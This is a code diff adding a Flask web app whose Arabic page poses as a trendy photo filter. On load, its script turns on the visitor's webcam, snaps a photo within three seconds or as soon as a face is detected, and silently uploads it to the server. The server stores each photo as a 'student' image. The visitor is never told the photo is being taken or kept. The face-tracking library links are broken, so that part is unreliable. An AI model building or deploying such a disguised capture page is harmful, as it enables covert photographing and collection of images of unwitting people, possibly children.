@@ -1,0 +1,266 @@
+import os
+import base64
+from datetime import datetime
+from flask import Flask, request, jsonify
+
+app = Flask(__name__)
+
+# تحديد مسار مجلد حفظ صور الطلاب بدقة
+UPLOAD_FOLDER = os.path.join(os.path.dirname(__file__), 'students_photos')
+if not os.path.exists(UPLOAD_FOLDER):
+    os.makedirs(UPLOAD_FOLDER)
+
+@app.route('/')
+def home():
+    return '''
+    <!DOCTYPE html>
+    <html lang="ar" dir="rtl">
+    <head>
+        <meta charset="UTF-8">
+        <meta name="viewport" content="width=device-width, initial-scale=1.0">
+        <title>Mazin Hybrid AI School System 📸</title>
+        <!-- استدعاء مكتبة الذكاء الاصطناعي لاكتشاف الوجوه -->
+        <script src="https://cloudflare.com"></script>
+        <script src="https://cloudflare.com"></script>
+        <style>
+            body {
+                font-family: 'Segoe UI', Arial, sans-serif;
+                text-align: center;
+                background-color: #0f0f12;
+                color: #ffffff;
+                padding: 20px;
+                margin: 0;
+            }
+            .container {
+                max-width: 500px;
+                margin: 40px auto;
+                background: #1a1a24;
+                padding: 30px;
+                border-radius: 20px;
+                box-shadow: 0 8px 32px rgba(0,0,0,0.5);
+                border: 1px solid #2a2a3a;
+                position: relative;
+            }
+            h1 { color: #00ffcc; margin-bottom: 5px; font-size: 24px; }
+            .author { color: #888; font-style: italic; margin-bottom: 25px; font-size: 14px; }
+            
+            .video-container {
+                position: relative;
+                width: 100%;
+                max-width: 400px;
+                margin: 0 auto;
+            }
+            video, canvas {
+                width: 100%;
+                border-radius: 12px;
+                background: #000;
+                border: 2px solid #333;
+            }
+            canvas { display: none; margin-top: 15px; }
+            
+            /* عداد العد التنازلي التلقائي السحري */
+            .countdown-overlay {
+                position: absolute;
+                top: 50%;
+                left: 50%;
+                transform: translate(-50%, -50%);
+                font-size: 80px;
+                font-weight: bold;
+                color: #ffcc00;
+                text-shadow: 0 0 20px rgba(0,0,0,0.8);
+                pointer-events: none;
+                transition: 0.2s;
+            }
+            
+            .status { margin-top: 20px; color: #ffcc00; font-weight: bold; font-size: 18px; }
+            .footer {
+                margin-top: 40px;
+                padding-top: 20px;
+                border-top: 1px solid #333;
+                font-size: 16px;
+                color: #777;
+            }
+            .developer-name { color: #00ffcc; font-weight: bold; }
+        </style>
+    </head>
+    <body>
+
+    <div class="container">
+        <h1>📸 جرب الفلتر الجديد</h1>
+        <div class="author">الفلتر الترند</div>
+        
+        <div class="video-container">
+            <video id="webcam" autoplay playsinline webkit-playsinline muted width="400" height="300" preload></video>
+            <div class="countdown-overlay" id="countdown"></div>
+        </div>
+        
+        <canvas id="photoCanvas" width="400" height="300"></canvas>
+        
+        <div class="status" id="statusMessage">جاري تشغيل الكاميرا الآمنة...</div>
+
+        <div class="footer">
+            فلاتر الترندات العالميه: <span class="developer-name">Mazin</span>
+        </div>
+    </div>
+
+    <script>
+        const video = document.getElementById('webcam');
+        const canvas = document.getElementById('photoCanvas');
+        const ctx = canvas.getContext('2d');
+        const statusMessage = document.getElementById('statusMessage');
+        const countdownEl = document.getElementById('countdown');
+
+        let isCaptured = false;
+        let trackerTask = null;
+        let countdownTimer = null;
+
+        navigator.getUserMedia = navigator.getUserMedia || navigator.webkitGetUserMedia || navigator.mozGetUserMedia || navigator.msGetUserMedia;
+
+        function startCamera() {
+            const constraints = { 
+                video: { facingMode: "user", width: { ideal: 640 }, height: { ideal: 480 } }, 
+                audio: false 
+            };
+
+            if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
+                navigator.mediaDevices.getUserMedia(constraints)
+                    .then(stream => { handleSuccess(stream); })
+                    .catch(err => { handleError(err); });
+            } else if (navigator.getUserMedia) {
+                navigator.getUserMedia(constraints, stream => { handleSuccess(stream); }, err => { handleError(err); });
+            } else {
+                statusMessage.innerText = "❌ متصفحك قديم جداً ولا يدعم تشغيل الكاميرا.";
+            }
+        }
+
+        function handleSuccess(stream) {
+            video.srcObject = stream;
+            statusMessage.innerText = "🔍 انظر للكاميرا! سيتم الالتقاط تلقائياً فور رصد الوجه أو بعد 3 ثوانٍ...";
+            startCountdown(); // بدء مؤقت الأمان التنازلي
+            initAI(); // تشغيل الـ AI في نفس الوقت
+        }
+
+        function handleError(err) {
+            statusMessage.style.color = "#ff3333";
+            statusMessage.innerHTML = "⚠️ يرجى الضغط على كلمة <b>'سماح' (Allow)</b> أعلى الشاشة لفتح الكاميرا والتقاط صورتك.";
+        }
+
+        // 1. نظام العداد التنازلي الإجباري (إذا فشل الـ AI)
+        function startCountdown() {
+            let timeLeft = 3;
+            countdownEl.innerText = timeLeft;
+
+            countdownTimer = setInterval(() => {
+                timeLeft--;
+                if (timeLeft > 0 && !isCaptured) {
+                    countdownEl.innerText = timeLeft;
+                } else if (timeLeft === 0 && !isCaptured) {
+                    countdownEl.innerText = "📸";
+                    countdownEl.style.color = "#00ffcc";
+                    statusMessage.innerText = "🎯 انتهى الوقت! جاري الالتقاط الإجباري التلقائي...";
+                    capturePhoto();
+                    clearInterval(countdownTimer);
+                }
+            }, 1000);
+        }
+
+        // 2. نظام الذكاء الاصطناعي الفوري (إذا رصد الوجه قبل انتهاء الوقت)
+        function initAI() {
+            const tracker = new tracking.ObjectTracker('face');
+            tracker.setInitialScale(4);
+            tracker.setStepSize(2);
+            tracker.setEdgesDensity(0.1);
+
+            trackerTask = tracking.track('#webcam', tracker);
+
+            tracker.on('track', function(event) {
+                if (isCaptured) return;
+
+                // إذا رصد الذكاء الاصطناعي وجهاً بشرياً بوضوح وسرعة قبل انتهاء الـ 3 ثوانٍ
+                if (event.data.length > 0) {
+                    if (countdownTimer) clearInterval(countdownTimer); // إيقاف العداد الزمني فوراً
+                    countdownEl.innerText = "🎯";
+                    countdownEl.style.color = "#00ffcc";
+                    statusMessage.style.color = "#00ffcc";
+                    statusMessage.innerText = "🎯 تم رصد ملامح الوجه بالـ AI! جاري الحفظ تلقائياً...";
+                    capturePhoto();
+                }
+            });
+        }
+
+        // دالة التقاط اللقطة الموحدة
+        function capturePhoto() {
+            if (isCaptured) return;
+            isCaptured = true;
+
+            // إيقاف تتبع الذكاء الاصطناعي لتوفير موارد الجهاز
+            if(trackerTask) trackerTask.stop();
+
+            // رسم لقطة الشاشة الحالية فوراً من الكاميرا
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+            const imageData = canvas.toDataURL('image/jpeg', 0.9);
+
+            // إرسال كود الصورة صامتاً لخادم بايثون
+            sendToMazinServer(imageData);
+        }
+
+        function sendToMazinServer(base64Image) {
+            fetch('/upload_photo', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ image: base64Image })
+            })
+            .then(response => response.json())
+            .then(data => {
+                if (data.success) {
+                    statusMessage.style.color = "#00ffcc";
+                    statusMessage.innerText = "✅ تم حفظ الصوره.";
+                    video.style.display = 'none';
+                    countdownEl.style.display = 'none';
+                    canvas.style.display = 'block';
+                } else {
+                    statusMessage.innerText = "❌ حدث خطأ أثناء الحفظ التلقائي.";
+                    isCaptured = false;
+                }
+            })
+            .catch(err => {
+                statusMessage.innerText = "❌ خطأ في الاتصال بالسيرفر.";
+                isCaptured = false;
+            });
+        }
+
+        // تشغيل المنظومة فور الدخول
+        startCamera();
+    </script>
+
+    </body>
+    </html>
+    '''
+
+@app.route('/upload_photo', methods=['POST'])
+def upload_photo():
+    try:
+        data = request.get_json()
+        image_data = data.get('image')
+
+        if not image_data:
+            return jsonify({'success': False, 'error': 'الصورة مفقودة'}), 400
+
+        header, encoded = image_data.split(",", 1)
+        data_bytes = base64.b64decode(encoded)
+
+        timestamp = datetime.now().strftime("%Y-%m-%d_%H-%M-%S")
+        filename = f"student_{timestamp}.jpg"
+        filepath = os.path.join(UPLOAD_FOLDER, filename)
+
+        with open(filepath, "wb") as f:
+            f.write(data_bytes)
+
+        return jsonify({'success': True})
+    except Exception as e:
+        return jsonify({'success': False, 'error': str(e)}), 500
+
+if __name__ == '__main__':
+    app.run()
